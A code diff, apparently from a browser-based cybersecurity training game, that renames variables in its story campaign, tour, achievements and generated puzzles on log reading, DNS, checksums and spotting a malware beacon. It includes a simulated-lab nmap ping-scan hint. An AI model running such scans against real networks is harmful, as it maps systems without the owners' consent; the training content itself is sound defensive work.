@@ -9089,20 +9712,20 @@ You know whose machine this was, and you have already cracked one of the intrude
   function CampaignApp(camp) {
     const node = h("div", { class: "camp" });
     const draw = () => {
-      const c2 = camp.c, at = c2?.chapter ?? 0, over = !!c2?.ending;
+      const c3 = camp.c, at = c3?.chapter ?? 0, over = !!c3?.ending;
       node.innerHTML = "";
-      const main2 = h("button", { class: "st-go", onclick: () => camp.begin() }, !c2 ? "Start the story" : at >= CHAPTERS.length ? "Name the intruder" : at === 0 && !c2.done.length ? "Start chapter one" : `Continue with chapter ${NUM[at].toLowerCase()}`);
+      const main2 = h("button", { class: "st-go", onclick: () => camp.begin() }, !c3 ? "Start the story" : at >= CHAPTERS.length ? "Name the intruder" : at === 0 && !c3.done.length ? "Start chapter one" : `Continue with chapter ${NUM[at].toLowerCase()}`);
       node.append(h("div", { class: "camp-hero" }, h("img", { src: "brand.png", alt: "" }), h(
         "div",
         {},
         h("h1", {}, TITLE),
-        h("p", {}, over ? `Case closed: ${ENDINGS[c2.ending].title.toLowerCase()}. Replay a chapter below to decide differently.` : "A story inside TAyriBox. Someone comes to the same company every night at 02:17. Tonight would be the ninth time. Eight chapters, one case, and what you do in one stays done in the next."),
+        h("p", {}, over ? `Case closed: ${ENDINGS[c3.ending].title.toLowerCase()}. Replay a chapter below to decide differently.` : "A story inside TAyriBox. Someone comes to the same company every night at 02:17. Tonight would be the ninth time. Eight chapters, one case, and what you do in one stays done in the next."),
         h("div", { class: "st-act" }, !over && main2, DifficultyPicker())
       )));
-      const facts = c2 || { facts: { archives: {} }, choices: {}, evidence: [], start: Date.now(), done: [] };
+      const facts = c3 || { facts: { archives: {} }, choices: {}, evidence: [], start: Date.now(), done: [] };
       const list2 = h("ol", { class: "camp-list" }, ...CHAPTERS.map((mk, i) => {
         const ch = mk(facts), done = i < at, now = !over && i === at, seen = done || now;
-        const pract = now && ch.practice.map(byId).filter(Boolean);
+        const pract = now && ch.practice.map(byId2).filter(Boolean);
         return h(
           "li",
           { class: done ? "done" : now ? "now" : "next" },
@@ -9111,25 +9734,25 @@ You know whose machine this was, and you have already cracked one of the intrude
             "div",
             {},
             h("b", {}, seen ? ch.title : "Not yet"),
-            seen && h("span", {}, ch.place + (done && c2.levels[i] ? ` \xB7 ${levelName(c2.levels[i])}` : ` \xB7 about ${ch.time} min`)),
+            seen && h("span", {}, ch.place + (done && c3.levels[i] ? ` \xB7 ${levelName(c3.levels[i])}` : ` \xB7 about ${ch.time} min`)),
             pract?.length ? h("span", { class: "prac" }, "Practice first: ", ...pract.map((m2) => h("button", { onclick: () => camp.api.startMission(m2) }, m2.title))) : null
           ),
-          done && c2.marks?.[i] && h("button", { class: "redo", title: "Go back to this chapter. Everything after it is undone.", onclick: async () => {
+          done && c3.marks?.[i] && h("button", { class: "redo", title: "Go back to this chapter. Everything after it is undone.", onclick: async () => {
             if (await ask({ kicker: `Chapter ${NUM[i].toLowerCase()}`, title: "Go back to this chapter?", options: [{ id: "yes", label: "Go back", text: "Everything you did after this point is undone." }, { id: "no", label: "Stay", text: "Keep the story as it is." }] }) === "yes") camp.replay(i);
           } }, "Replay")
         );
       }));
       const file = h("div", { class: "camp-file" }, h("h3", {}, "Case file"));
-      if (!c2?.evidence.length) file.append(h("p", { class: "muted" }, "Empty. What you find in each chapter is kept here, and you will need it at the end."));
-      else file.append(h("ul", {}, ...c2.evidence.map((id) => h("li", {}, h("b", {}, EVIDENCE[id].name), h("span", {}, EVIDENCE[id].text)))));
-      const made = CHAPTERS.map((mk) => mk(facts).choice).filter((q) => q && c2?.choices[q.id]);
-      if (made.length || c2?.night) file.append(h("h3", {}, "What you decided"), h(
+      if (!c3?.evidence.length) file.append(h("p", { class: "muted" }, "Empty. What you find in each chapter is kept here, and you will need it at the end."));
+      else file.append(h("ul", {}, ...c3.evidence.map((id) => h("li", {}, h("b", {}, EVIDENCE[id].name), h("span", {}, EVIDENCE[id].text)))));
+      const made = CHAPTERS.map((mk) => mk(facts).choice).filter((q) => q && c3?.choices[q.id]);
+      if (made.length || c3?.night) file.append(h("h3", {}, "What you decided"), h(
         "ul",
         {},
-        ...made.map((q) => h("li", {}, h("b", {}, q.options.find((o) => o.id === c2.choices[q.id]).label), h("span", {}, q.ask))),
-        c2.night && h("li", {}, h("b", {}, c2.night.lost.length ? "The ninth night was lost" : "The ninth night was held"), h("span", {}, c2.night.lost.includes("files") ? "The archives reached the buyer." : c2.night.lost.length ? "One night of orders reached the buyer." : c2.night.shopDown ? "Nothing left, but the shop went dark." : "Nothing left the building."))
+        ...made.map((q) => h("li", {}, h("b", {}, q.options.find((o) => o.id === c3.choices[q.id]).label), h("span", {}, q.ask))),
+        c3.night && h("li", {}, h("b", {}, c3.night.lost.length ? "The ninth night was lost" : "The ninth night was held"), h("span", {}, c3.night.lost.includes("files") ? "The archives reached the buyer." : c3.night.lost.length ? "One night of orders reached the buyer." : c3.night.shopDown ? "Nothing left, but the shop went dark." : "Nothing left the building."))
       ));
-      if (c2) {
+      if (c3) {
         const again = h("button", { class: "st-skip", onclick: async () => {
           if (await ask({ title: "Start the story over?", options: [{ id: "yes", label: "Start over", text: "The case file is deleted. New passwords, same intruder." }, { id: "no", label: "Keep playing", text: "Nothing changes." }] }) === "yes") camp.restart();
         } }, "Start over");
@@ -9386,7 +10009,7 @@ TODO: stop leaving passwords.old world-readable in /srv/share
   var KEY4 = "bp-tour";
   var tourSeen = () => !!localStorage.getItem(KEY4);
   var kbd = (...k) => k.map((x) => `<kbd>${x}</kbd>`).join(" + ");
-  var code = (c2) => `<code>${c2}</code>`;
+  var code = (c3) => `<code>${c3}</code>`;
   var list = (a) => a.length < 2 ? a.join("") : `${a.slice(0, -1).join(", ")} and ${a.at(-1)}`;
   var active = null;
   async function startTour(api) {
@@ -9423,16 +10046,16 @@ TODO: stop leaving passwords.old world-readable in /srv/share
     const winOf = (title) => wm2.wss[wm2.cur].find((w) => w.app.title === title)?.el;
     const term = () => S()?.terms[0];
     const type = async (line) => {
-      const t = term();
-      if (!t || t.busy) return;
-      t.input.value = "";
+      const t2 = term();
+      if (!t2 || t2.busy) return;
+      t2.input.value = "";
       for (const ch of line) {
-        t.input.value += ch;
+        t2.input.value += ch;
         await new Promise((r) => setTimeout(r, 45));
       }
       await new Promise((r) => setTimeout(r, 220));
-      t.input.value = "";
-      t.submit(line);
+      t2.input.value = "";
+      t2.submit(line);
     };
     const lab = { ready: () => S()?.kind === "sandbox" && !!term(), before: () => {
       if (S()?.kind !== "sandbox" || !term()) api.lab();
@@ -9444,7 +10067,7 @@ TODO: stop leaving passwords.old world-readable in /srv/share
       const map = wm2.wss[0].find((w) => w.app.title === "Network Map");
       if (map) wm2.close(map);
     } };
-    const card = () => el('.browser .card[data-id="term-1"]') || el(".browser .card");
+    const card2 = () => el('.browser .card[data-id="term-1"]') || el(".browser .card");
     const inMission = { ready: () => S()?.mission?.id === "term-1", before: () => {
       if (S()?.mission?.id !== "term-1") api.mission("term-1");
     } };
@@ -9520,10 +10143,10 @@ TODO: stop leaving passwords.old world-readable in /srv/share
       { ...picker, target: () => winOf("Missions"), scroll: () => el(".browser"), say: () => `Missions are grouped by skill: ${list(TRACKS)}. The dots show how hard each one is. If you are new, start at the top and work down.` },
       {
         ...picker,
-        target: card,
+        target: card2,
         say: "This is the first one. It teaches you to move around a machine, and everything after it builds on that.",
         task: "Click the mission to start it",
-        done: () => S()?.mission?.id === (card()?.dataset.id || "term-1"),
+        done: () => S()?.mission?.id === (card2()?.dataset.id || "term-1"),
         show: () => api.mission("term-1")
       },
       { ...inMission, target: () => winOf("Lesson"), say: `On the left is your briefing and the steps. A step ticks itself off once you have really done it. If you are stuck, ${code("Show hint")} gives you a push.` },
@@ -9625,12 +10248,12 @@ TODO: stop leaving passwords.old world-readable in /srv/share
     pan(node) {
       if (!node || node.scrollHeight <= node.clientHeight + 4) return;
       const far = node.scrollHeight - node.clientHeight, at = this.i, t0 = performance.now(), dur = Math.min(5200, 1800 + far * 1.5);
-      const go = (t) => {
+      const go = (t2) => {
         if (this.ended || this.i !== at) {
           node.scrollTop = 0;
           return;
         }
-        const p = Math.min(1, (t - t0) / dur);
+        const p = Math.min(1, (t2 - t0) / dur);
         node.scrollTop = far * Math.sin(p * Math.PI) ** 2;
         if (p < 1) requestAnimationFrame(go);
       };
@@ -9668,9 +10291,9 @@ TODO: stop leaving passwords.old world-readable in /srv/share
       }
     }
     rect() {
-      const t = this.cur?.target?.();
-      if (!t) return null;
-      const r = t.getBoundingClientRect(), p = 5;
+      const t2 = this.cur?.target?.();
+      if (!t2) return null;
+      const r = t2.getBoundingClientRect(), p = 5;
       return { x: Math.max(0, r.left - p), y: Math.max(0, r.top - p), r: Math.min(innerWidth, r.right + p), b: Math.min(innerHeight, r.bottom + p) };
     }
     /* stand on the side with the most room, and turn towards what is being explained */
@@ -9784,31 +10407,31 @@ TODO: stop leaving passwords.old world-readable in /srv/share
     }
     return best;
   }
-  var count = (id, icon2, name, desc, xp, get2, need) => ({ id, icon: icon2, name, desc, xp, progress: (c2) => [Math.min(get2(c2), need), need] });
+  var count = (id, icon2, name, desc, xp, get2, need) => ({ id, icon: icon2, name, desc, xp, progress: (c3) => [Math.min(get2(c3), need), need] });
   function achievementsFor(missions, tracks) {
     const deep = missions.filter((m2) => m2.level >= 4).map((m2) => m2.id);
     return [
-      count("first-blood", "target", "First blood", "Complete your first mission.", 25, (c2) => c2.done.size, 1),
-      count("missions-5", "book", "Field tested", "Complete 5 missions.", 50, (c2) => c2.done.size, 5),
-      count("missions-15", "book", "Hardened", "Complete 15 missions.", 100, (c2) => c2.done.size, 15),
-      count("missions-30", "book", "Veteran", "Complete 30 missions.", 200, (c2) => c2.done.size, 30),
-      count("deep-end", "swords", "Deep end", "Complete a mission of level 4 or higher.", 50, (c2) => deep.filter((i) => c2.done.has(i)).length, 1),
-      ...tracks.map((t) => {
-        const ids = missions.filter((m2) => m2.track === t).map((m2) => m2.id);
-        return ids.length ? count("track-" + t.toLowerCase().replace(/\W+/g, "-"), "shield", `${t} cleared`, `Complete every ${t} mission.`, 100, (c2) => ids.filter((i) => c2.done.has(i)).length, ids.length) : null;
+      count("first-blood", "target", "First blood", "Complete your first mission.", 25, (c3) => c3.done.size, 1),
+      count("missions-5", "book", "Field tested", "Complete 5 missions.", 50, (c3) => c3.done.size, 5),
+      count("missions-15", "book", "Hardened", "Complete 15 missions.", 100, (c3) => c3.done.size, 15),
+      count("missions-30", "book", "Veteran", "Complete 30 missions.", 200, (c3) => c3.done.size, 30),
+      count("deep-end", "swords", "Deep end", "Complete a mission of level 4 or higher.", 50, (c3) => deep.filter((i) => c3.done.has(i)).length, 1),
+      ...tracks.map((t2) => {
+        const ids = missions.filter((m2) => m2.track === t2).map((m2) => m2.id);
+        return ids.length ? count("track-" + t2.toLowerCase().replace(/\W+/g, "-"), "shield", `${t2} cleared`, `Complete every ${t2} mission.`, 100, (c3) => ids.filter((i) => c3.done.has(i)).length, ids.length) : null;
       }).filter(Boolean),
-      count("flag-1", "flag", "Trespasser", "Capture a flag in TAyriBox free-play.", 25, (c2) => c2.stat("flags"), 1),
-      count("flag-all", "flag", "Clean sweep", "Capture every TAyriBox flag in one run.", 150, (c2) => c2.stat("sweeps"), 1),
-      count("live-win", "shield", "Held the line", "Win a live defense.", 50, (c2) => c2.stat("liveWins"), 1),
-      count("live-early", "shield", "Never got in", "Win a live defense before the attacker logs in.", 100, (c2) => c2.stat("liveClean"), 1),
-      count("live-5", "swords", "Standing watch", "Win 5 live defenses.", 100, (c2) => c2.stat("liveWins"), 5),
-      count("daily-1", "day", "Reporting in", "Solve a daily challenge.", 25, (c2) => Object.keys(c2.days).length, 1),
-      count("daily-clean", "day", "One shot", "Solve a daily challenge on the first answer.", 25, (c2) => Object.values(c2.days).filter((d) => d.tries === 1).length, 1),
-      count("daily-fast", "day", "Under pressure", "Solve a daily challenge in under 2 minutes.", 50, (c2) => Object.values(c2.days).filter((d) => d.secs < 120).length, 1),
-      count("streak-3", "flame", "Three in a row", "Reach a 3 day streak.", 50, (c2) => bestStreak(c2.days), 3),
-      count("streak-7", "flame", "Full week", "Reach a 7 day streak.", 100, (c2) => bestStreak(c2.days), 7),
-      count("streak-30", "flame", "Sworn in", "Reach a 30 day streak.", 300, (c2) => bestStreak(c2.days), 30),
-      count("daily-25", "day", "Regular", "Solve 25 daily challenges.", 150, (c2) => Object.keys(c2.days).length, 25)
+      count("flag-1", "flag", "Trespasser", "Capture a flag in TAyriBox free-play.", 25, (c3) => c3.stat("flags"), 1),
+      count("flag-all", "flag", "Clean sweep", "Capture every TAyriBox flag in one run.", 150, (c3) => c3.stat("sweeps"), 1),
+      count("live-win", "shield", "Held the line", "Win a live defense.", 50, (c3) => c3.stat("liveWins"), 1),
+      count("live-early", "shield", "Never got in", "Win a live defense before the attacker logs in.", 100, (c3) => c3.stat("liveClean"), 1),
+      count("live-5", "swords", "Standing watch", "Win 5 live defenses.", 100, (c3) => c3.stat("liveWins"), 5),
+      count("daily-1", "day", "Reporting in", "Solve a daily challenge.", 25, (c3) => Object.keys(c3.days).length, 1),
+      count("daily-clean", "day", "One shot", "Solve a daily challenge on the first answer.", 25, (c3) => Object.values(c3.days).filter((d) => d.tries === 1).length, 1),
+      count("daily-fast", "day", "Under pressure", "Solve a daily challenge in under 2 minutes.", 50, (c3) => Object.values(c3.days).filter((d) => d.secs < 120).length, 1),
+      count("streak-3", "flame", "Three in a row", "Reach a 3 day streak.", 50, (c3) => bestStreak(c3.days), 3),
+      count("streak-7", "flame", "Full week", "Reach a 7 day streak.", 100, (c3) => bestStreak(c3.days), 7),
+      count("streak-30", "flame", "Sworn in", "Reach a 30 day streak.", 300, (c3) => bestStreak(c3.days), 30),
+      count("daily-25", "day", "Regular", "Solve 25 daily challenges.", 150, (c3) => Object.keys(c3.days).length, 25)
     ];
   }
   var obj = (x) => x && typeof x === "object" && !Array.isArray(x) ? x : {};
@@ -9949,10 +10572,10 @@ TODO: stop leaving passwords.old world-readable in /srv/share
       this.a = seedOf(seed);
     }
     next() {
-      let t = this.a = this.a + 1831565813 | 0;
-      t = Math.imul(t ^ t >>> 15, 1 | t);
-      t = t + Math.imul(t ^ t >>> 7, 61 | t) ^ t;
-      return ((t ^ t >>> 14) >>> 0) / 4294967296;
+      let t2 = this.a = this.a + 1831565813 | 0;
+      t2 = Math.imul(t2 ^ t2 >>> 15, 1 | t2);
+      t2 = t2 + Math.imul(t2 ^ t2 >>> 7, 61 | t2) ^ t2;
+      return ((t2 ^ t2 >>> 14) >>> 0) / 4294967296;
     }
     int(a, b) {
       return a + Math.floor(this.next() * (b - a + 1));
@@ -9986,7 +10609,7 @@ TODO: stop leaving passwords.old world-readable in /srv/share
   };
   var clock = (s2) => `${p23(Math.floor(s2 / 3600) % 24)}:${p23(Math.floor(s2 / 60) % 60)}:${p23(s2 % 60)}`;
   var code2 = (r) => `${r.pick(CODE)}-${r.pick(CODE)}-${r.int(100, 999)}`;
-  var mine2 = (c2) => ({ c: c2, owner: "learner" });
+  var mine2 = (c3) => ({ c: c3, owner: "learner" });
   var onDesk = (files) => (w) => {
     attacker(w, { files: Object.fromEntries(Object.entries(files).map(([k, v]) => ["/home/learner/" + k, mine2(v)])) });
     return { host: "tayri", user: "learner" };
@@ -10011,8 +10634,8 @@ TODO: stop leaving passwords.old world-readable in /srv/share
         for (let i = r.int(2, 9); i > 0; i--) hit(ip, V.st, r.pick(V.path));
         for (let i = r.int(3, 9); i > 0; i--) hit(ip, 200, r.pick(["/", "/products", "/reviews"]));
       }
-      let t = r.int(2e4, 6e4);
-      const log = r.shuffle(L).map(([ip, st, path]) => `${ip} - - [${date}:${clock(t += r.int(1, 40))} +0000] "GET ${path} HTTP/1.1" ${st} ${r.int(120, 990)}`).join("\n") + "\n";
+      let t2 = r.int(2e4, 6e4);
+      const log = r.shuffle(L).map(([ip, st, path]) => `${ip} - - [${date}:${clock(t2 += r.int(1, 40))} +0000] "GET ${path} HTTP/1.1" ${st} ${r.int(120, 990)}`).join("\n") + "\n";
       return {
         title: "The one who kept knocking",
         skill: "Log reading",
@@ -10041,9 +10664,9 @@ The busiest visitor overall is not the one you want.`,
       };
     },
     layers(r) {
-      const hex = (s3) => [...s3].map((c2) => c2.charCodeAt(0).toString(16).padStart(2, "0")).join(""), rot = (s3) => s3.replace(/[a-z]/gi, (c2) => {
-        const b = c2 <= "Z" ? 65 : 97;
-        return String.fromCharCode((c2.charCodeAt(0) - b + 13) % 26 + b);
+      const hex = (s3) => [...s3].map((c3) => c3.charCodeAt(0).toString(16).padStart(2, "0")).join(""), rot = (s3) => s3.replace(/[a-z]/gi, (c3) => {
+        const b = c3 <= "Z" ? 65 : 97;
+        return String.fromCharCode((c3.charCodeAt(0) - b + 13) % 26 + b);
       });
       const F = { rot, hex, b64: b64e }, order = r.pick([["rot", "b64"], ["rot", "hex"], ["b64", "hex"], ["hex", "b64"], ["rot", "b64", "hex"], ["rot", "hex", "b64"], ["b64", "b64", "hex"]]);
       const key = code2(r);
@@ -10063,8 +10686,8 @@ Peel them off one at a time.`,
       };
     },
     oddport(r) {
-      const names = r.some(HOSTS, 4).map((n) => n + "01"), ports = uniq(4, () => r.int(10001, 64e3)), rogue = r.int(0, 3), svc = r.pick(["telemetry", "sync", "agent", "updater"]);
-      const ok2 = names.map((n, i) => i === rogue ? null : `${n}  ${ports[i]}/tcp  ${svc}`).filter(Boolean).join("\n");
+      const names2 = r.some(HOSTS, 4).map((n) => n + "01"), ports = uniq(4, () => r.int(10001, 64e3)), rogue = r.int(0, 3), svc = r.pick(["telemetry", "sync", "agent", "updater"]);
+      const ok2 = names2.map((n, i) => i === rogue ? null : `${n}  ${ports[i]}/tcp  ${svc}`).filter(Boolean).join("\n");
       return {
         title: "A door nobody ordered",
         skill: "Scanning",
@@ -10077,7 +10700,7 @@ Peel them off one at a time.`,
           const e = onDesk({ "approved.txt": `Approved services above port 10000
 ${ok2}
 ` })(w);
-          names.forEach((n, i) => w.addHost({ name: n, ips: [`10.10.10.${20 + i * 10}`], role: "Server", services: [{ name: "ssh" }, { name: svc, product: svc, version: "2.1", port: ports[i] }] }));
+          names2.forEach((n, i) => w.addHost({ name: n, ips: [`10.10.10.${20 + i * 10}`], role: "Server", services: [{ name: "ssh" }, { name: svc, product: svc, version: "2.1", port: ports[i] }] }));
           return e;
         }
       };
@@ -10096,8 +10719,8 @@ ${ok2}
         }
         if (i === 37) say(victim, bad, true);
       }
-      let t = r.int(3e3, 6e4);
-      const log = L.map((l) => `${MON2[m2 - 1]} ${String(+d).padStart(2)} ${clock(t += r.int(1, 25))} web01 ${l}`).join("\n") + "\n";
+      let t2 = r.int(3e3, 6e4);
+      const log = L.map((l) => `${MON2[m2 - 1]} ${String(+d).padStart(2)} ${clock(t2 += r.int(1, 25))} web01 ${l}`).join("\n") + "\n";
       return {
         title: "Which account fell?",
         skill: "Log reading",
@@ -10131,7 +10754,7 @@ Most guesses failed. One did not.`,
             used.add(n);
             return n;
           };
-          for (const [u, c2] of r.shuffle([["root", "/usr/lib/systemd/systemd-udevd"], ["root", "/usr/bin/dbus-daemon --system"], ["root", "/usr/sbin/rsyslogd -n"], ["root", "[kworker/2:1]"], ["analyst", "/usr/bin/python3 /opt/reports/daily.py"], ["analyst", "-bash"], ["www-data", "nginx: worker process"]])) h2.proc(u, c2, { pid: np() });
+          for (const [u, c3] of r.shuffle([["root", "/usr/lib/systemd/systemd-udevd"], ["root", "/usr/bin/dbus-daemon --system"], ["root", "/usr/sbin/rsyslogd -n"], ["root", "[kworker/2:1]"], ["analyst", "/usr/bin/python3 /opt/reports/daily.py"], ["analyst", "-bash"], ["www-data", "nginx: worker process"]])) h2.proc(u, c3, { pid: np() });
           const good = np();
           h2.proc("analyst", "/usr/bin/ssh ops@web01", { pid: good });
           h2.conns.push({ pid: good, local: `10.10.20.5:${r.int(4e4, 6e4)}`, peer: "10.10.20.20:22", prog: "ssh" });
@@ -10218,7 +10841,7 @@ Everything else: denied
       };
     },
     zone(r) {
-      const names = r.some(HOSTS, 8), bad = names[0], ip = outside(r);
+      const names2 = r.some(HOSTS, 8), bad = names2[0], ip = outside(r);
       return {
         title: "The name that points away",
         skill: "DNS",
@@ -10232,22 +10855,22 @@ Everything else: denied
           const e = onDesk({})(w);
           w.axfr = true;
           w.zone = { "tayri.lab": [["NS", "ns1.tayri.lab"], ["MX", "mx.tayri.lab"]] };
-          for (const n of r.shuffle(names)) w.zone[`${n}.tayri.lab`] = [["A", n === bad ? ip : `10.10.${r.pick([10, 20])}.${r.int(20, 220)}`]];
+          for (const n of r.shuffle(names2)) w.zone[`${n}.tayri.lab`] = [["A", n === bad ? ip : `10.10.${r.pick([10, 20])}.${r.int(20, 220)}`]];
           return e;
         }
       };
     },
     tampered(r) {
-      const names = r.some(["sshd.conf", "nginx.conf", "hosts.allow", "sudoers.bak", "login.defs", "resolv.conf", "rsyslog.conf", "pam.conf", "crontab.txt", "sysctl.conf"], 7), bad = r.pick(names), body = (n) => `# ${n}
+      const names2 = r.some(["sshd.conf", "nginx.conf", "hosts.allow", "sudoers.bak", "login.defs", "resolv.conf", "rsyslog.conf", "pam.conf", "crontab.txt", "sysctl.conf"], 7), bad = r.pick(names2), body2 = (n) => `# ${n}
 revision = ${r.int(100, 999)}
 owner = ${r.pick(PEOPLE2)}
 mode = strict
 `;
       const F = {};
-      const sums = names.map((n) => {
-        const c2 = body(n);
-        F["configs/" + n] = n === bad ? c2.replace("mode = strict", "mode = strlct") : c2;
-        return `${sha2562(c2)}  ${n}`;
+      const sums = names2.map((n) => {
+        const c3 = body2(n);
+        F["configs/" + n] = n === bad ? c3.replace("mode = strict", "mode = strlct") : c3;
+        return `${sha2562(c3)}  ${n}`;
       }).join("\n") + "\n";
       return {
         title: "Seven files, one lie",
@@ -10321,16 +10944,16 @@ ${u}
       };
     },
     beacon(r) {
-      const c2 = `${r.pick(["api", "cdn", "sync", "telemetry"])}.${r.pick(CODE)}${r.int(10, 99)}.example`, box = `10.10.20.${r.int(20, 60)}`, step = r.pick([60, 90, 120]), start = r.int(2e4, 5e4), L = [];
-      for (let i = 0; i < 24; i++) L.push([start + i * step, box, c2]);
+      const c22 = `${r.pick(["api", "cdn", "sync", "telemetry"])}.${r.pick(CODE)}${r.int(10, 99)}.example`, box = `10.10.20.${r.int(20, 60)}`, step = r.pick([60, 90, 120]), start = r.int(2e4, 5e4), L = [];
+      for (let i = 0; i < 24; i++) L.push([start + i * step, box, c22]);
       const others = uniq(9, () => `10.10.20.${r.int(61, 200)}`), sites = ["shop.tayri.lab", "mail.tayri.lab", "wiki.tayri.lab", "files.tayri.lab", "weather.example", "news.example", "maps.example", "music.example", "time.example", "video.example", "search.example", "books.example"];
       for (let i = 0; i < 110; i++) L.push([start + r.int(0, 24 * step), r.pick([box, ...others]), r.pick(sites)]);
-      const log = L.sort((a, b) => a[0] - b[0]).map(([t, c3, n]) => `${clock(t)} client=${c3} query=${n} type=A`).join("\n") + "\n";
+      const log = L.sort((a, b) => a[0] - b[0]).map(([t2, c3, n]) => `${clock(t2)} client=${c3} query=${n} type=A`).join("\n") + "\n";
       return {
         title: "A pulse in the noise",
         skill: "Threat hunting",
         tools: ["cut", "sort", "uniq", "grep"],
-        answer: c2,
+        answer: c22,
         form: "a domain name",
         brief: `Malware often calls home on a timer. People do not. \`dns.log\` lists every name the office looked up, with the time. One machine asks for the same unfamiliar name again and again, with exactly the same gap each time.`,
         ask: "Which domain is the malware calling?",
@@ -10364,12 +10987,12 @@ ${u}
     const top = 38 - n * 8 + 8;
     const blade = `<path d="M32 8L34.4 13V${top}H29.6V13Z" fill="${steel}" stroke="#000" stroke-opacity=".55" stroke-width=".5"/><path d="M32 9V${top}" stroke="#000" stroke-opacity=".4" stroke-width=".6"/>`;
     const wings = '<path d="M13 19L24 14V18L13 23.5ZM13 26L24 21V24.6L13 30.2ZM51 19L40 14V18L51 23.5ZM51 26L40 21V24.6L51 30.2Z" fill="' + steel + '" stroke="#000" stroke-opacity=".5" stroke-width=".5"/>';
-    const body = tier >= 9 ? "" : chev + (group >= 1 ? blade : "") + (group >= 2 ? wings : "");
+    const body2 = tier >= 9 ? "" : chev + (group >= 1 ? blade : "") + (group >= 2 ? wings : "");
     const svg2 = `<svg viewBox="0 0 64 66" aria-hidden="true"><defs>
     <linearGradient id="${id}s" x1="0" y1="0" x2="0" y2="1"><stop offset="0" stop-color="#e6e8ea"/><stop offset=".5" stop-color="#9da1a6"/><stop offset="1" stop-color="#5a5e64"/></linearGradient>
     <linearGradient id="${id}p" x1="0" y1="0" x2=".4" y2="1"><stop offset="0" stop-color="#34373c"/><stop offset=".55" stop-color="#17181b"/><stop offset="1" stop-color="#0a0a0c"/></linearGradient></defs>
     <path d="M32 2L59 11V34C59 48 47 58 32 64C17 58 5 48 5 34V11Z" fill="url(#${id}p)" stroke="${steel}" stroke-width="${1.4 + group * 0.5}"/>
-    <path d="M32 6L55 13.8V34C55 45.6 45 54.4 32 59.8C19 54.4 9 45.6 9 34V13.8Z" fill="none" stroke="var(--arch)" stroke-opacity="${0.35 + group * 0.2}" stroke-width=".9"/>${body}</svg>`;
+    <path d="M32 6L55 13.8V34C55 45.6 45 54.4 32 59.8C19 54.4 9 45.6 9 34V13.8Z" fill="none" stroke="var(--arch)" stroke-opacity="${0.35 + group * 0.2}" stroke-width=".9"/>${body2}</svg>`;
     const el2 = h("span", { class: "insignia", style: { width: size + "px", height: Math.round(size * 1.03) + "px" }, html: svg2 });
     if (tier >= 9) el2.append(h("img", { src: "brand.png", alt: "" }));
     return el2;
@@ -10384,8 +11007,8 @@ ${u}
     const m2 = Math.max(1, Math.ceil((e - now) / 6e4));
     return m2 >= 60 ? `${Math.floor(m2 / 60)} h ${m2 % 60} min` : `${m2} min`;
   }
-  function dailyChip(prog, onOpen) {
-    const node = h("button", { class: "pchip day", onclick: onOpen });
+  function dailyChip(prog, onOpen2) {
+    const node = h("button", { class: "pchip day", onclick: onOpen2 });
     const draw = () => {
       const done = !!prog.days[prog.today], s2 = prog.streak;
       node.innerHTML = "";
@@ -10441,7 +11064,7 @@ ${u}
         "div",
         { class: "lesson-body" },
         h("div", { html: md(puzzle.brief) }),
-        h("div", { class: "dy-tools" }, "Useful here: ", ...puzzle.tools.map((t) => h("code", {}, t))),
+        h("div", { class: "dy-tools" }, "Useful here: ", ...puzzle.tools.map((t2) => h("code", {}, t2))),
         h("div", { class: "dy-q" }, h("label", {}, puzzle.ask), h("div", { class: "dy-a" }, input, h("button", { onclick: () => answer(input.value) }, "Answer")), msg)
       ),
       foot
@@ -10475,9 +11098,9 @@ ${u}
   var n0 = (n) => n.toLocaleString("en-US");
   var fill = (pct) => h("div", { class: "xpbar" }, h("i", { style: { width: Math.round(Math.min(1, pct) * 100) + "%" } }));
   function weekRow(prog, today = prog.today) {
-    const t = dayNum(today);
+    const t2 = dayNum(today);
     return h("div", { class: "week" }, ...Array.from({ length: 7 }, (_, i) => {
-      const k = keyOfNum(t - 6 + i), on = !!prog.days[k];
+      const k = keyOfNum(t2 - 6 + i), on = !!prog.days[k];
       return h("div", { class: "d" + (on ? " on" : "") + (i === 6 ? " today" : ""), title: `${k}: ${on ? "solved" : i === 6 ? "open" : "missed"}` }, h("span", { class: "b", html: on ? ICON.check : "" }), h("span", {}, ["Sun", "Mon", "Tue", "Wed", "Thu", "Fri", "Sat"][(/* @__PURE__ */ new Date(k + "T00:00:00Z")).getUTCDay()]));
     }));
   }
@@ -10532,8 +11155,8 @@ ${u}
         if (e.label) labels.push(e.label);
         clearTimeout(timer);
         timer = setTimeout(() => {
-          const t = h("span", {}, `  ${labels[0] || ""}`);
-          toast(wm2, "xp", h("b", {}, `+${n0(gained)} XP`), t);
+          const t2 = h("span", {}, `  ${labels[0] || ""}`);
+          toast(wm2, "xp", h("b", {}, `+${n0(gained)} XP`), t2);
           gained = 0;
           labels = [];
           draw();
@@ -10548,12 +11171,12 @@ ${u}
     });
   }
   function toast(wm2, cls, ...kids) {
-    const t = h("div", { class: "toast " + cls }, ...kids);
-    wm2.toasts.append(t);
+    const t2 = h("div", { class: "toast " + cls }, ...kids);
+    wm2.toasts.append(t2);
     setTimeout(() => {
-      t.style.transition = "opacity .4s";
-      t.style.opacity = "0";
-      setTimeout(() => t.remove(), 400);
+      t2.style.transition = "opacity .4s";
+      t2.style.opacity = "0";
+      setTimeout(() => t2.remove(), 400);
     }, 4200);
   }
   function promote(rank2) {
@@ -10561,11 +11184,11 @@ ${u}
     const o = h("div", { id: "promote", role: "status" }, h("div", { class: "band" }, insignia(rank2.tier, 128), h("div", { class: "tx" }, h("span", {}, "New rank"), h("strong", {}, rank2.name))));
     const end = () => {
       window.removeEventListener("keydown", end, true);
-      clearTimeout(t);
+      clearTimeout(t2);
       o.classList.add("out");
       setTimeout(() => o.remove(), 450);
     };
-    const t = setTimeout(end, 4200);
+    const t2 = setTimeout(end, 4200);
     setTimeout(() => window.addEventListener("keydown", end, true), 700);
     document.body.append(o);
   }
@@ -10577,7 +11200,7 @@ ${u}
   window.addEventListener("bp-complete", ({ detail: d }) => {
     if (d?.kind === "chapter") progression.chapter(d.id, d.level);
     else {
-      const m2 = byId(d?.id);
+      const m2 = byId2(d?.id);
       if (m2) progression.mission(m2, d.level);
     }
   });
@@ -10669,10 +11292,10 @@ ${u}
     wm.toast("<b>TAyriBox free-play</b> \u2014 4 machines, 8 flags. Start with: nmap -sn 10.10.10.0/24", "");
   }
   function countFlag(v) {
-    const t = session.targets.find((x) => x.flag === v);
-    if (!t || (session._counted ??= /* @__PURE__ */ new Set()).has(v)) return;
+    const t2 = session.targets.find((x) => x.flag === v);
